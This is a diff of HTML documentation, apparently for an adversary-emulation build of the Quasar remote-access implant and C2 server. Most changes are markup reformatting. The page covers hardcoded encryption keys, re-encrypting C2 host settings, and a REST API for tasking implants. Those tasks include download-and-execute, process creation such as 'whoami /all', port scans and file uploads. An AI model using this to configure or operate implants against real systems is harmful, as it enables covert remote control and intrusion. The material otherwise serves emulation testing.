-        <doc-anchor-trigger class="header-anchor-trigger" to="#troubleshooting-and-logging">#</doc-anchor-trigger>
-        <span>Troubleshooting and Logging</span>
-    </h2>
-</doc-anchor-target>
-<p>Currently, the implant writes to a log file <code v-pre>clientmanagement.log</code> in its current working directory.
+<h2 id="troubleshooting-and-logging">Troubleshooting and Logging</h2>
+<p>Currently, the implant writes to a log file <code translate="no" v-pre>clientmanagement.log</code> in its current working directory.
 In debug mode, the log entries are in plaintext.
 In release mode, Each log entry is a base64-encoded encrypted message.
-AES-256-CBC encryption is used with a hardcoded key: <code v-pre>cc4acde9286d68e6a540c93576d2169106d8affda5123f3dfbdf9eb2fd3278e6</code>.
-To decrypt the logs, please use the Evals c2 server utility python script <code v-pre>decryptquasarlogs.py</code>:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+AES-256-CBC encryption is used with a hardcoded key: <code translate="no" v-pre>cc4acde9286d68e6a540c93576d2169106d8affda5123f3dfbdf9eb2fd3278e6</code>.
+To decrypt the logs, please use the Evals c2 server utility python script <code translate="no" v-pre>decryptquasarlogs.py</code>:</p>
+<div id="troubleshooting-and-logging-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">python3 decryptquasarlogs.py -i /path/to/encrypted/logs -o out.txt</code></pre>
 </doc-codeblock></div>
 <p>Here are some potential problems that you may run into with either the Quasar server or client, and how you can go about troubleshooting them:</p>
 <ul>
-<li><p>Can&#x27;t start a client process</p>
+<li>
+<p>Can&#x27;t start a client process</p>
 <ul>
-<li>Check the logs to see at what point the client process terminates. Note that only one instance of a Quasar client can run on a target machineat a time, since Quasar checks for the global mutex.</li>
+<li>Check the logs to see at what point the client process terminates. Note that only one instance of a Quasar client can run on a target machine
+at a time, since Quasar checks for the global mutex.</li>
 </ul>
 </li>
-<li><p>Client won&#x27;t connect to the C2 server</p>
+<li>
+<p>Client won&#x27;t connect to the C2 server</p>
 <ul>
-<li>Check for any error messages in the log file, and ensure your client settings are set to connect to the correct server and thatthe certificate information is correct.</li>
+<li>Check for any error messages in the log file, and ensure your client settings are set to connect to the correct server and that
+the certificate information is correct.</li>
 </ul>
 </li>
-<li><p>Connection seems to hang between Quasar server and client</p>
+<li>
+<p>Connection seems to hang between Quasar server and client</p>
 <ul>
 <li>If your client process is alive, but you can&#x27;t seem to task it via API, try restarting the Quasar server so the connection can reset.</li>
-<li>In the log file output, try searching for <code v-pre>disconnect</code> to get an idea of the root cause.</li>
+<li>In the log file output, try searching for <code translate="no" v-pre>disconnect</code> to get an idea of the root cause.</li>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="encryption">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#encryption">#</doc-anchor-trigger>
-        <span>Encryption</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="encryption">Encryption</h2>
 <p>Quasar client settings are encrypted and authenticated using AES-256-CBC and SHA256 HMAC.
-The <code v-pre>ENCRYPTIONKEY</code> setting value is used as a passphrase to derive the AES and HMAC keys via PBKDF2 (50000 iterations, SHA256 hashing function, salt value <code v-pre>b0a0f82bbff1d2b5dab062a0bfe4312e3d9efaf34cd929292bc2a93d323b09ef</code>).
-Currently, the setting value of <code v-pre>&quot;D088E59E5C03F101FFC97A8469FE5C6E3C3380EC&quot;</code> will generate the following keys:</p>
+The <code translate="no" v-pre>ENCRYPTIONKEY</code> setting value is used as a passphrase to derive the AES and HMAC keys via PBKDF2 (50000 iterations, SHA256 hashing function, salt value <code translate="no" v-pre>b0a0f82bbff1d2b5dab062a0bfe4312e3d9efaf34cd929292bc2a93d323b09ef</code>).
+Currently, the setting value of <code translate="no" v-pre>&quot;D088E59E5C03F101FFC97A8469FE5C6E3C3380EC&quot;</code> will generate the following keys:</p>
 <ul>
-<li>AES: <code v-pre>1767c472eb822fb4e012fa605a6b546389a04a4997121f4189d307fb64e94eba</code></li>
-<li>HMAC auth: <code v-pre>f7a6d3cf948610539b9991fccd858ac1a74c482e56c2c373c72157d2e4c1494de58cc18439f2dde0c3f293188072fe3f831e16ddb0d768621bba1b1705ec9f42</code></li>
+<li>AES: <code translate="no" v-pre>1767c472eb822fb4e012fa605a6b546389a04a4997121f4189d307fb64e94eba</code></li>
+<li>HMAC auth: <code translate="no" v-pre>f7a6d3cf948610539b9991fccd858ac1a74c482e56c2c373c72157d2e4c1494de58cc18439f2dde0c3f293188072fe3f831e16ddb0d768621bba1b1705ec9f42</code></li>
 </ul>
-<p>String literal setting values in <code v-pre>Quasar.Client/Config/Settings.cs</code> are base64-encoded ciphertext blobs: HMAC(IV + ciphertext) + IV + ciphertext.
-These values are decoded and decrypted when the client starts up. Note that since these values are hardcoded, changing settings will require re-encrypting and regenerating HMAC hashes. You may use the <code v-pre>config_enc_util.py</code> utility to generate these (Note: recommended to run this script on Linux to avoid quote issues on Windows.)</p>
+<p>String literal setting values in <code translate="no" v-pre>Quasar.Client/Config/Settings.cs</code> are base64-encoded ciphertext blobs: HMAC(IV + ciphertext) + IV + ciphertext.
+These values are decoded and decrypted when the client starts up. Note that since these values are hardcoded, changing settings will require re-encrypting and regenerating HMAC hashes. You may use the <code translate="no" v-pre>config_enc_util.py</code> utility to generate these (Note: recommended to run this script on Linux to avoid quote issues on Windows.)</p>
 <p>Usage:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="encryption-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">pip3 install pycryptodome
 python3 config_enc_util.py -p [ENCRYPTIONKEY password value] -i &quot;string to encrypt and encode&quot;</code></pre>
 </doc-codeblock></div>
 <p>Example:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="encryption-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">python3 config_enc_util.py -p D088E59E5C03F101FFC97A8469FE5C6E3C3380EC -i &quot;https://www.google.com/&quot;</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="build">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#build">#</doc-anchor-trigger>
-        <span>Build</span>
-    </h2>
-</doc-anchor-target>
+<h2 id="build">Build</h2>
 <p>Built using Visual Studio and .NET 4.7.2.</p>
-<doc-anchor-target id="quasar-server">
-    <h1>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#quasar-server">#</doc-anchor-trigger>
-        <span>Quasar Server</span>
-    </h1>
-</doc-anchor-target>
-<doc-anchor-target id="usage-1">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#usage-1">#</doc-anchor-trigger>
-        <span>Usage</span>
-    </h2>
-</doc-anchor-target>
+<h1 id="quasar-server">Quasar Server</h1>
+<h2 id="usage-1">Usage</h2>
 <p>To run the Quasar Server, provide the path to the certificate file as well as the IP address for the REST API server to bind to:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="usage-1-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">.\Quasar.exe [-c CERT_FILE_PATH] [-ip REST_API_BIND_ADDR] [-p|port REST_API_PORT]</code></pre>
 </doc-codeblock></div>
 <p>By default, the REST API server will bind to all interfaces and listen on port 8888. If no certificate file path is provided, the Quasar
-Server will attempt to read the <code v-pre>quasar.p12</code> file from the same directory as the <code v-pre>Quasar.exe</code> binary.</p>
+Server will attempt to read the <code translate="no" v-pre>quasar.p12</code> file from the same directory as the <code translate="no" v-pre>Quasar.exe</code> binary.</p>
 <p>For example:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="usage-1-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none"># REST API server will only listen on 10.0.2.9:8000
 .\Quasar.exe -ip 10.0.2.9 -p 8000 -c quasar.p12
 
 # REST API server will listen on all interfaces on default port 8888
 .\Quasar.exe -c quasar.p12</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="creating-or-changing-server-certificates">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#creating-or-changing-server-certificates">#</doc-anchor-trigger>
-        <span>Creating or Changing Server Certificates</span>
-    </h3>
-</doc-anchor-target>
-<p>If using the Quasar server for the first time, you will need to generate a <code v-pre>quasar.p12</code> certificate and update the Quasar client setting values.</p>
+<h3 id="creating-or-changing-server-certificates">Creating or Changing Server Certificates</h3>
+<p>If using the Quasar server for the first time, you will need to generate a <code translate="no" v-pre>quasar.p12</code> certificate and update the Quasar client setting values.</p>
 <p>To generate a new certificate:</p>
 <ul>
-<li>Run the server without the <code v-pre>-c</code> flag and without an existing <code v-pre>quasar.p12</code> cert in the server&#x27;s working directory</li>
+<li>Run the server without the <code translate="no" v-pre>-c</code> flag and without an existing <code translate="no" v-pre>quasar.p12</code> cert in the server&#x27;s working directory</li>
 <li>When the Quasar Certificate Wizard popup appears, click &quot;Create&quot; and then wait for the certificate details to populate the window. Click &quot;Save&quot; and then &quot;Ok&quot;.</li>
-<li>A filesystem window will appear showing where the <code v-pre>quasar.p12</code> cert file was generated, and the Quasar server GUI will also appear.</li>
-<li>Open the <code v-pre>QuasarServerLogs.txt</code> log file in the Quasar server&#x27;s working directory, find the <code v-pre>Quasar Options</code> line, and make note of the following values:
+<li>A filesystem window will appear showing where the <code translate="no" v-pre>quasar.p12</code> cert file was generated, and the Quasar server GUI will also appear.</li>
+<li>Open the <code translate="no" v-pre>QuasarServerLogs.txt</code> log file in the Quasar server&#x27;s working directory, find the <code translate="no" v-pre>Quasar Options</code> line, and make note of the following values:
 <ul>
-<li><code v-pre>Encryption key</code></li>
-<li><code v-pre>Server Cert (base64)</code></li>
-<li><code v-pre>Server Cert Signature (base64)</code></li>
+<li><code translate="no" v-pre>Encryption key</code></li>
+<li><code translate="no" v-pre>Server Cert (base64)</code></li>
+<li><code translate="no" v-pre>Server Cert Signature (base64)</code></li>
 </ul>
 </li>
 </ul>
 <p>The below log output provides an example</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="creating-or-changing-server-certificates-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">[DEBUG] 2025-02-06 18:08:18: Quasar Options:
 [DEBUG] 2025-02-06 18:08:18: Encryption key: 7DA227310A3CF11510AB8EF7221638F366530CDF
 [DEBUG] 2025-02-06 18:08:18: Server Cert (base64):
@@ -396,8 +334,8 @@ Server will attempt to read the <code v-pre>quasar.p12</code> file from the same
 [DEBUG] 2025-02-06 18:08:18: O0IFdXaFfMyfq6a52... (truncated for readability)
 [INFO] 2025-02-06 18:08:18: Listening...</code></pre>
 </doc-codeblock></div>
-<p>Now that the Quasar server certificate has changed, you will need to replace several Quasar client setting values that are decrypted at run-time using the certificate. These values are in the <code v-pre>Quasar.Client\Config\Settings.cs</code> file, and they need to be re-encrypted and replaced using the <code v-pre>resources/config_enc_util.py</code> Python script on a Linux machine. You can reference the below commands to see which settings need to be reencrypted and replaced, and you can replace the values according to your environment and cert encryption key. Note that for the <code v-pre>-p</code> script argument, you will need to use the <code v-pre>Encryption key</code> value from the Quasar server logs (in the above example log output, <code v-pre>7DA227310A3CF11510AB8EF7221638F366530CDF</code>).</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<p>Now that the Quasar server certificate has changed, you will need to replace several Quasar client setting values that are decrypted at run-time using the certificate. These values are in the <code translate="no" v-pre>Quasar.Client\Config\Settings.cs</code> file, and they need to be re-encrypted and replaced using the <code translate="no" v-pre>resources/config_enc_util.py</code> Python script on a Linux machine. You can reference the below commands to see which settings need to be reencrypted and replaced, and you can replace the values according to your environment and cert encryption key. Note that for the <code translate="no" v-pre>-p</code> script argument, you will need to use the <code translate="no" v-pre>Encryption key</code> value from the Quasar server logs (in the above example log output, <code translate="no" v-pre>7DA227310A3CF11510AB8EF7221638F366530CDF</code>).</p>
+<div id="creating-or-changing-server-certificates-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash"># HOSTS value - replace the example localhost:4782 C2 address 
 # with a semicolon-separated list of your C2 server values 
 # (e.g. host1:443;host2:80;). 
@@ -433,56 +371,36 @@ python3 config_enc_util.py -p 7DA227310A3CF11510AB8EF7221638F366530CDF -i &quot;
 # DOWNLOADURL value for the client to use to check for internet connectivity
 python3 config_enc_util.py -p 7DA227310A3CF11510AB8EF7221638F366530CDF -i &quot;https://www.google.com/&quot;</code></pre>
 </doc-codeblock></div>
-<p>For each Python script invocation, copy the output into the corresponding string setting value in <code v-pre>Settings.cs</code>.</p>
-<p>Also make sure to update the <code v-pre>ENCRYPTIONKEY</code> setting value with the encryption key hex string (e.g. <code v-pre>7DA227310A3CF11510AB8EF7221638F366530CDF</code>). This string must not be encrypted or further encoded.</p>
+<p>For each Python script invocation, copy the output into the corresponding string setting value in <code translate="no" v-pre>Settings.cs</code>.</p>
+<p>Also make sure to update the <code translate="no" v-pre>ENCRYPTIONKEY</code> setting value with the encryption key hex string (e.g. <code translate="no" v-pre>7DA227310A3CF11510AB8EF7221638F366530CDF</code>). This string must not be encrypted or further encoded.</p>
 <p>Once you have replaced the setting values, rebuild the client binary. Your client should now be able to connect to the Quasar Server.</p>
-<doc-anchor-target id="changing-client-settings">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#changing-client-settings">#</doc-anchor-trigger>
-        <span>Changing Client Settings</span>
-    </h3>
-</doc-anchor-target>
-<p>If you need to change client settings such as the Quasar server address, log directory, or mutex value, you will need to encrypt and encode the new setting value and replace the old one in the <code v-pre>Quasar.Client\Config\Settings.cs</code> source code file and rebuild the client binary.</p>
-<p>If using the same Quasar server certificate as before, you can use the existing <code v-pre>ENCRYPTIONKEY</code> value and the <code v-pre>config_enc_util.py</code> Python script to generate the new encrypted/encoded setting value. Otherwise, if you are using a different certificate, follow the instructions in the <doc-anchor-trigger to="#creating-or-changing-server-certificates">Creating or Changing Server Certificates section</doc-anchor-trigger>.</p>
-<doc-anchor-target id="logging">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#logging">#</doc-anchor-trigger>
-        <span>Logging</span>
-    </h2>
-</doc-anchor-target>
-<p>Server logs are written in plaintext to <code v-pre>QuasarServerLogs.txt</code> in the server&#x27;s current working directory.</p>
-<doc-anchor-target id="rest-api-functionality">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#rest-api-functionality">#</doc-anchor-trigger>
-        <span>REST API Functionality</span>
-    </h2>
-</doc-anchor-target>
+<h3 id="changing-client-settings">Changing Client Settings</h3>
+<p>If you need to change client settings such as the Quasar server address, log directory, or mutex value, you will need to encrypt and encode the new setting value and replace the old one in the <code translate="no" v-pre>Quasar.Client\Config\Settings.cs</code> source code file and rebuild the client binary.</p>
+<p>If using the same Quasar server certificate as before, you can use the existing <code translate="no" v-pre>ENCRYPTIONKEY</code> value and the <code translate="no" v-pre>config_enc_util.py</code> Python script to generate the new encrypted/encoded setting value. Otherwise, if you are using a different certificate, follow the instructions in the <doc-anchor-trigger to="#creating-or-changing-server-certificates">Creating or Changing Server Certificates section</doc-anchor-trigger>.</p>
+<h2 id="logging">Logging</h2>
+<p>Server logs are written in plaintext to <code translate="no" v-pre>QuasarServerLogs.txt</code> in the server&#x27;s current working directory.</p>
+<h2 id="rest-api-functionality">REST API Functionality</h2>
 <p>The Quasar C2 server REST API was designed to be compatible with the existing Evals C2 server framework - users can use the corresponding Evals C2 handler to
 track and manage Quasar implant sessions. Typically, users will not need to make raw API requests, as the Evals C2 handler will take care of those under the hood.
-Most use cases will be satisfied by using the existing <code v-pre>evalsC2client.py</code> script.</p>
+Most use cases will be satisfied by using the existing <code translate="no" v-pre>evalsC2client.py</code> script.</p>
 <p>The REST API server will listen on port 8888 by default.</p>
-<p>Files that the Quasar implant uploads to the Quasar server via API tasking will be stored in the <code v-pre>uploads</code> folder in the Quasar server&#x27;s current working directory.</p>
+<p>Files that the Quasar implant uploads to the Quasar server via API tasking will be stored in the <code translate="no" v-pre>uploads</code> folder in the Quasar server&#x27;s current working directory.</p>
 <p>The following endpoints and features are supported:</p>
-<doc-anchor-target id="view-existing-session-information">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#view-existing-session-information">#</doc-anchor-trigger>
-        <span>View Existing Session Information</span>
-    </h3>
-</doc-anchor-target>
-<p><code v-pre>GET /api/beacons</code> - fetch a JSON list of active Quasar implant sessions. The return format for a Quasar implant session dictionary is as follows:</p>
+<h3 id="view-existing-session-information">View Existing Session Information</h3>
+<p><code translate="no" v-pre>GET /api/beacons</code> - fetch a JSON list of active Quasar implant sessions. The return format for a Quasar implant session dictionary is as follows:</p>
 <ul>
-<li><code v-pre>id</code>: the implant&#x27;s unique ID</li>
-<li><code v-pre>username</code>: username of the user that the implant is running under</li>
-<li><code v-pre>hostname</code>: hostname of the machine on which the implant is running</li>
-<li><code v-pre>ip_addr</code>: IP address of the machine on which the implant is running</li>
-<li><code v-pre>os</code>: target machine operating system</li>
-<li><code v-pre>account_type</code>: account type of the implant user. Possible values: <code v-pre>Admin</code>, <code v-pre>User</code>, <code v-pre>Guest</code></li>
-<li><code v-pre>tag</code>: implant tag for categorization purposes</li>
-<li><code v-pre>country_code</code>: country code of the target machine</li>
-<li><code v-pre>hardware_id</code>: hardware ID of the target machine</li>
+<li><code translate="no" v-pre>id</code>: the implant&#x27;s unique ID</li>
+<li><code translate="no" v-pre>username</code>: username of the user that the implant is running under</li>
+<li><code translate="no" v-pre>hostname</code>: hostname of the machine on which the implant is running</li>
+<li><code translate="no" v-pre>ip_addr</code>: IP address of the machine on which the implant is running</li>
+<li><code translate="no" v-pre>os</code>: target machine operating system</li>
+<li><code translate="no" v-pre>account_type</code>: account type of the implant user. Possible values: <code translate="no" v-pre>Admin</code>, <code translate="no" v-pre>User</code>, <code translate="no" v-pre>Guest</code></li>
+<li><code translate="no" v-pre>tag</code>: implant tag for categorization purposes</li>
+<li><code translate="no" v-pre>country_code</code>: country code of the target machine</li>
+<li><code translate="no" v-pre>hardware_id</code>: hardware ID of the target machine</li>
 </ul>
 <p>Example:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="view-existing-session-information-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none"># GET /api/beacons
 [
     {
@@ -498,62 +416,52 @@ Most use cases will be satisfied by using the existing <code v-pre>evalsC2client
     }
 ]</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="task-implants">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#task-implants">#</doc-anchor-trigger>
-        <span>Task Implants</span>
-    </h3>
-</doc-anchor-target>
-<p><code v-pre>GET /api/tasks/{task_id}</code> - Fetch a JSON dictionary containing information for the Quasar implant task pertaining to the given <code v-pre>task_id</code>.
+<h3 id="task-implants">Task Implants</h3>
+<p><code translate="no" v-pre>GET /api/tasks/{task_id}</code> - Fetch a JSON dictionary containing information for the Quasar implant task pertaining to the given <code translate="no" v-pre>task_id</code>.
 The response dictionary format varies depending on the type of task, but they will always contain the following fields:</p>
 <ul>
-<li><code v-pre>task_id</code>: string representing the task ID</li>
-<li><code v-pre>task_type</code>: int representing the task type (e.g. <code v-pre>1</code> for process creation)</li>
-<li><code v-pre>task_status</code>: int representing the task status
+<li><code translate="no" v-pre>task_id</code>: string representing the task ID</li>
+<li><code translate="no" v-pre>task_type</code>: int representing the task type (e.g. <code translate="no" v-pre>1</code> for process creation)</li>
+<li><code translate="no" v-pre>task_status</code>: int representing the task status
 <ul>
-<li><code v-pre>0</code> means that the task was carried out successfully</li>
-<li><code v-pre>1</code> means the task errored out</li>
-<li><code v-pre>2</code> means that the task is pending</li>
+<li><code translate="no" v-pre>0</code> means that the task was carried out successfully</li>
+<li><code translate="no" v-pre>1</code> means the task errored out</li>
+<li><code translate="no" v-pre>2</code> means that the task is pending</li>
 </ul>
 </li>
-<li><code v-pre>task_status_msg</code>: string providing extra details on <code v-pre>task_status</code>, such as an error message for a <code v-pre>task_status</code> of <code v-pre>2</code>.</li>
+<li><code translate="no" v-pre>task_status_msg</code>: string providing extra details on <code translate="no" v-pre>task_status</code>, such as an error message for a <code translate="no" v-pre>task_status</code> of <code translate="no" v-pre>2</code>.</li>
 </ul>
-<p><code v-pre>POST /api/tasks</code> - create a task (non-file transfer. For file transfers, use the <code v-pre>/api/transfers</code> endpoint) for the implant to execute, such as creating a process. Requires POST data consisting of a JSON dictionary with the following fields:</p>
+<p><code translate="no" v-pre>POST /api/tasks</code> - create a task (non-file transfer. For file transfers, use the <code translate="no" v-pre>/api/transfers</code> endpoint) for the implant to execute, such as creating a process. Requires POST data consisting of a JSON dictionary with the following fields:</p>
 <ul>
-<li><code v-pre>client_id</code>: string containing the ID of the Quasar implant to task</li>
-<li><code v-pre>task_type</code>: int representing the type of the task to execute.
+<li><code translate="no" v-pre>client_id</code>: string containing the ID of the Quasar implant to task</li>
+<li><code translate="no" v-pre>task_type</code>: int representing the type of the task to execute.
 <ul>
-<li><code v-pre>1</code> for process creation</li>
-<li><code v-pre>5</code> to initiate a port scan</li>
+<li><code translate="no" v-pre>1</code> for process creation</li>
+<li><code translate="no" v-pre>5</code> to initiate a port scan</li>
 </ul>
 </li>
 <li>The remaining fields depend on the type of task to perform.</li>
 </ul>
-<doc-anchor-target id="process-creation-tasks">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#process-creation-tasks">#</doc-anchor-trigger>
-        <span>Process Creation Tasks</span>
-    </h3>
-</doc-anchor-target>
-<p>For process creation tasks (<code v-pre>task_type</code> of <code v-pre>1</code>), include the following fields in the POST JSON dictionary:</p>
+<h3 id="process-creation-tasks">Process Creation Tasks</h3>
+<p>For process creation tasks (<code translate="no" v-pre>task_type</code> of <code translate="no" v-pre>1</code>), include the following fields in the POST JSON dictionary:</p>
 <ul>
-<li><code v-pre>proc_path</code>: (optional) string containing path to the binary to execute. If ommitted, <code v-pre>download_url</code> and <code v-pre>download_dst</code> will be used to determine which file to execute.</li>
-<li><code v-pre>proc_args</code>: (optional) string containing the process arguments. Multiple arguments must be combined into a single string, such as <code v-pre>&quot;/flag word1 word2&quot;</code></li>
-<li><code v-pre>download_url</code>: (optional) URL string pointing to the file to download and execute with <code v-pre>proc_args</code>, if provided. If <code v-pre>download_dst</code> is provided, the file will be saved to that path, otherwise a random name is selected with an <code v-pre>.exe</code> extension. This field is only required if <code v-pre>proc_path</code> is not provided.</li>
-<li><code v-pre>download_dst</code>: (optional) filepath string indicating where to save the file downloaded from <code v-pre>download_url</code></li>
-<li><code v-pre>use_shell</code>: (optional) boolean indicating whether or not to use the operating system shell to start the process. Default is <code v-pre>false</code>. For more information, please refer to the <a href="https://learn.microsoft.com/en-us/dotnet/api/system.diagnostics.processstartinfo.useshellexecute?view=netframework-4.7.2" class="outbound" target="_blank"><span>Microsoft documentation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><code v-pre>get_output</code>: (optional) boolean indicating whether or not to wait for the implant to wait for the process to complete and send stdout/stderr to the server. Default is <code v-pre>true</code>. Cannot be enabled if <code v-pre>use_shell</code> is also set to true - the server will set <code v-pre>get_output</code> to false if both are enabled. Note that the implant will wait for process completion in a separate thread in order to handle multiple tasks in parallel.</li>
-<li><code v-pre>no_window</code>: (optional) boolean indicating whether or not to start the process in a new window. Default is <code v-pre>true</code>. Note that some processes, such as <code v-pre>notepad.exe</code> will appear in a new window regardless. Mainly used to prevent command-line executables such as <code v-pre>hostname.exe</code> from briefly flashing a new window on execution.</li>
+<li><code translate="no" v-pre>proc_path</code>: (optional) string containing path to the binary to execute. If ommitted, <code translate="no" v-pre>download_url</code> and <code translate="no" v-pre>download_dst</code> will be used to determine which file to execute.</li>
+<li><code translate="no" v-pre>proc_args</code>: (optional) string containing the process arguments. Multiple arguments must be combined into a single string, such as <code translate="no" v-pre>&quot;/flag word1 word2&quot;</code></li>
+<li><code translate="no" v-pre>download_url</code>: (optional) URL string pointing to the file to download and execute with <code translate="no" v-pre>proc_args</code>, if provided. If <code translate="no" v-pre>download_dst</code> is provided, the file will be saved to that path, otherwise a random name is selected with an <code translate="no" v-pre>.exe</code> extension. This field is only required if <code translate="no" v-pre>proc_path</code> is not provided.</li>
+<li><code translate="no" v-pre>download_dst</code>: (optional) filepath string indicating where to save the file downloaded from <code translate="no" v-pre>download_url</code></li>
+<li><code translate="no" v-pre>use_shell</code>: (optional) boolean indicating whether or not to use the operating system shell to start the process. Default is <code translate="no" v-pre>false</code>. For more information, please refer to the <a href="https://learn.microsoft.com/en-us/dotnet/api/system.diagnostics.processstartinfo.useshellexecute?view=netframework-4.7.2" class="outbound" target="_blank"><span>Microsoft documentation</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><code translate="no" v-pre>get_output</code>: (optional) boolean indicating whether or not to wait for the implant to wait for the process to complete and send stdout/stderr to the server. Default is <code translate="no" v-pre>true</code>. Cannot be enabled if <code translate="no" v-pre>use_shell</code> is also set to true - the server will set <code translate="no" v-pre>get_output</code> to false if both are enabled. Note that the implant will wait for process completion in a separate thread in order to handle multiple tasks in parallel.</li>
+<li><code translate="no" v-pre>no_window</code>: (optional) boolean indicating whether or not to start the process in a new window. Default is <code translate="no" v-pre>true</code>. Note that some processes, such as <code translate="no" v-pre>notepad.exe</code> will appear in a new window regardless. Mainly used to prevent command-line executables such as <code translate="no" v-pre>hostname.exe</code> from briefly flashing a new window on execution.</li>
 </ul>
-<p>For <code v-pre>GET /api/tasks/{task_id}</code> requests pertaining to a process creation task, the response dictionary will contain the following fields in addition to the base response fields and the fields/values from the request dictionary:</p>
+<p>For <code translate="no" v-pre>GET /api/tasks/{task_id}</code> requests pertaining to a process creation task, the response dictionary will contain the following fields in addition to the base response fields and the fields/values from the request dictionary:</p>
 <ul>
-<li><code v-pre>pid</code>: int representing the process ID of the created process. Will be <code v-pre>-1</code> if the task hasn&#x27;t yet completed, since the implant sends this information to the C2 server.</li>
-<li><code v-pre>exit_code</code>: int representing the exit code of the created process. Will be <code v-pre>-1</code> if the process hasn&#x27;t yet finished. Only populated if <code v-pre>get_output</code> was set to true.</li>
-<li><code v-pre>stdout</code>: string representing the standard output of the process. Will be empty if the process hasn&#x27;t yet finished. Only populated if <code v-pre>get_output</code> was set to true.</li>
-<li><code v-pre>stderr</code>: string representing the standard error of the process. Will be empty if the process hasn&#x27;t yet finished. Only populated if <code v-pre>get_output</code> was set to true.</li>
+<li><code translate="no" v-pre>pid</code>: int representing the process ID of the created process. Will be <code translate="no" v-pre>-1</code> if the task hasn&#x27;t yet completed, since the implant sends this information to the C2 server.</li>
+<li><code translate="no" v-pre>exit_code</code>: int representing the exit code of the created process. Will be <code translate="no" v-pre>-1</code> if the process hasn&#x27;t yet finished. Only populated if <code translate="no" v-pre>get_output</code> was set to true.</li>
+<li><code translate="no" v-pre>stdout</code>: string representing the standard output of the process. Will be empty if the process hasn&#x27;t yet finished. Only populated if <code translate="no" v-pre>get_output</code> was set to true.</li>
+<li><code translate="no" v-pre>stderr</code>: string representing the standard error of the process. Will be empty if the process hasn&#x27;t yet finished. Only populated if <code translate="no" v-pre>get_output</code> was set to true.</li>
 </ul>
 <p>Examples:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="process-creation-tasks-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">## Process creation with args, not yet completed.
 # POST /api/tasks
 # POST data: '{&quot;client_id&quot;: &quot;0B4C114149C3E9A6CBEE590B72F08D4E&quot;, &quot;task_type&quot;: 1, &quot;proc_path&quot;: &quot;whoami.exe&quot;, &quot;proc_args&quot;: &quot;/all&quot; }'
@@ -635,25 +543,20 @@ The response dictionary format varies depending on the type of task, but they wi
     &quot;stderr&quot;: &quot;&quot;
 }</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="port-scan-tasks">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#port-scan-tasks">#</doc-anchor-trigger>
-        <span>Port Scan Tasks</span>
-    </h3>
-</doc-anchor-target>
